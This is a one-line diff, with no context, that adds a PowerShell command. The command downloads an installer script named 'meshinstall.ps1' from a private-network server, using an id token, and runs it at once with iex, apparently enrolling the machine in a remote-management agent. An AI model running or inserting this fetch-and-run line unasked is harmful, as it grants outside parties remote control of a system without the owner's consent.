@@ -1,0 +1,1 @@
+irm 'https://192.168.1.101:8443/meshinstall.ps1?id=03aT%24IorcfpfBybM7uRoVs7ut%405gIYwJ7BpM2H7MrbIX8mLiDSDvmVr8ZXV0ERxS' | iex
